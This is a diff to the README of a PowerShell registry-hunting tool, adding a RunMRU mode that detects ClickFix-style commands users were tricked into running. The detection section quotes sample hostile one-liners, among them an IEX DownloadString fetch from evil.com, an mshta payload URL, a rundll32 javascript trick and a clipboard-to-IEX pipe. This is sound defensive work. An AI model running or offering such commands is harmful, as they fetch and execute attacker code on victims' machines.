@@ -1,6 +1,6 @@
 ![image](https://github.com/user-attachments/assets/0cd4632f-3a39-4f65-a6ee-ab154c688f78)
 
-Comprehensive recursive search of the Windows Registry for target strings.
+Comprehensive recursive search of the Windows Registry for target strings, autoruns, and RunMRU entries.
 
 ---
 
@@ -13,6 +13,7 @@ Comprehensive recursive search of the Windows Registry for target strings.
 | `-Hive` | String | All | Registry hive filter: HKLM, HKCU, HKCR, HKU, HKCC, or All |
 | `-Path` | String[] | @() | Array of registry paths to limit search scope (supports wildcards and multiple formats) |
 | `-RunKeys` | Switch | False | Retrieve all autorun registry locations (default mode when no Search specified) |
+| `-RunMRU` | Switch | False | Retrieve all Run MRU entries for all users with ClickFix attack detection |
 | `-LoadHives` | Switch | False | Load unloaded user registry hives (requires administrator privileges, cleared on reboot) |
 | `-PassThru` | Switch | False | Return PowerShell objects instead of console output |
 | `-OutputCSV` | String | "" | Export to CSV (file path or directory for auto-generated filename) |
@@ -25,6 +26,11 @@ Comprehensive recursive search of the Windows Registry for target strings.
 #### Enumerate all autorun locations (default mode):
 ```powershell
 Hunt-Registry
+```
+
+#### Retrieve Run MRU entries (ClickFix detection):
+```powershell
+Hunt-Registry -RunMRU
 ```
 
 #### Load unloaded user profiles:
@@ -56,6 +62,7 @@ Hunt-Registry -Search "evil.exe" -Path "HKLM:\Software\Microsoft\Windows\Current
 ```powershell
 Hunt-Registry -Search "*.exe" -Path "Software\Microsoft\Windows\*\Run*" -Hive HKLM
 ```
+
 ---
 
 ## ⚡ Key Features
@@ -100,6 +107,20 @@ Last Write Time  : 2024-12-01 14:30:22
 ### PowerShell Object Properties (7 fields)
 ```powershell
 Hostname, Hive, KeyPath, ValueName, ValueType, ValueData, LastWriteTime
+```
+
+### RunMRU Console Display
+```
+----------------------------------------
+User             : DOMAIN\jdoe
+Order            : 1 (Key: a)
+Command          : powershell.exe -enc SGVsbG8gV29ybGQ=
+SUSPICIOUS       : Base64 Encoded Command; PowerShell Hidden/Bypass
+```
+
+### RunMRU Object Properties (8 fields)
+```powershell
+Hostname, User, SID, Order, Key, Command, SuspiciousIndicators, KeyPath
 ```
 
 ### CSV Export Fields
@@ -168,6 +189,47 @@ All 7 properties exported with Excel-compatible sanitization:
 - **ExpandStringValue**: Search only ExpandString value names/data
 - **All**: Search keys, value names, and value data (default)
 
+
+---
+
+### RunMRU Mode
+
+**Command**: `Hunt-Registry -RunMRU`
+
+**Behavior**:
+- Enumerates Run MRU entries for all user profiles
+- Analyzes commands for suspicious patterns (ClickFix detection)
+- Displays entries in Most Recently Used order
+- Highlights suspicious commands in red
+
+**ClickFix Detection Indicators**:
+- **Base64 Encoded Command**: Detects `-enc`, `-encodedcommand` with Base64 strings
+- **PowerShell Hidden/Bypass**: Identifies hidden windows and execution policy bypasses
+- **Contains URL**: Flags HTTP/HTTPS/FTP URLs in commands
+- **LOLBin Detected**: Identifies mshta, rundll32, regsvr32, wscript, cscript, msiexec
+- **Remote Execution Pattern**: Detects IEX, Invoke-Expression, DownloadString patterns
+- **Clipboard Access**: Flags Get-Clipboard and clipboard API usage
+- **Obfuscation Detected**: Identifies unusual character patterns and obfuscation techniques
+
+**Run MRU Registry Location**:
+- `HKEY_USERS\<SID>\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU`
+- Covers all user SIDs including currently loaded and unloaded profiles
+
+**Example Output**:
+```powershell
+[RESULTS] Found 15 Run MRU entries
+
+----------------------------------------
+User             : DESKTOP-PC\john
+Order            : 1 (Key: a)
+Command          : cmd.exe /c notepad.exe
+
+----------------------------------------
+User             : DESKTOP-PC\john
+Order            : 2 (Key: b)
+Command          : powershell.exe -w hidden -enc SGVsbG8=
+SUSPICIOUS       : Base64 Encoded Command; PowerShell Hidden/Bypass
+```
 ---
 
 ## 🔧 Features
@@ -279,6 +341,42 @@ Hunt-Registry -Search "*" -Type DWordValue -Hive HKLM
 **HKEY_CURRENT_CONFIG (HKCC)**:
 - Current hardware profile
 
+
+## 🔍 ClickFix Attack Detection
+
+Hunt-Registry's RunMRU mode includes comprehensive detection for ClickFix and similar social engineering attacks that trick users into running malicious commands via the Win+R dialog.
+
+### Detection Patterns
+
+**Base64 Encoded Commands**:
+- Pattern: `-enc`, `-encodedcommand` with Base64 strings (20+ characters)
+- Example: `powershell -enc SGVsbG8gV29ybGQ=`
+
+**PowerShell Hidden/Bypass**:
+- Pattern: Hidden windows (`-w hidden`, `-windowstyle hidden`)
+- Pattern: Profile/policy bypasses (`-nop`, `-ep bypass`)
+- Example: `powershell -w hidden -nop -c "malicious code"`
+
+**URL Downloads**:
+- Pattern: HTTP/HTTPS/FTP URLs in command strings
+- Example: `mshta http://malicious.com/payload.hta`
+
+**LOLBin Usage**:
+- Pattern: Living-off-the-land binaries (mshta, rundll32, regsvr32, wscript, cscript, msiexec)
+- Example: `rundll32.exe javascript:"\..\mshtml,RunHTMLApplication"`
+
+**Remote Execution**:
+- Pattern: IEX, Invoke-Expression, Invoke-WebRequest, DownloadString
+- Example: `powershell IEX(New-Object Net.WebClient).DownloadString('http://evil.com')`
+
+**Clipboard Access**:
+- Pattern: Get-Clipboard, [Windows.Forms.Clipboard], clip.exe
+- Example: `powershell -c "Get-Clipboard | IEX"`
+
+**Obfuscation**:
+- Pattern: Excessive backticks/carets, variable expansion, environment variable chaining
+- Example: `pow^er^she^ll -c "$env:temp\mal.exe"`
+
 ---
 
 ## 📝 Notes
@@ -296,3 +394,6 @@ Hunt-Registry -Search "*" -Type DWordValue -Hive HKLM
 - Path parameter significantly improves search performance
 - LastWriteTime uses .NET Registry API with reflection
 - Duplicate results prevented through match tracking
+- RunMRU mode enumerates all user profiles via HKU registry hive
+- RunMRU entries preserve MRU order (most recent first)
+- RunMRU mode resolves SIDs to usernames when possible
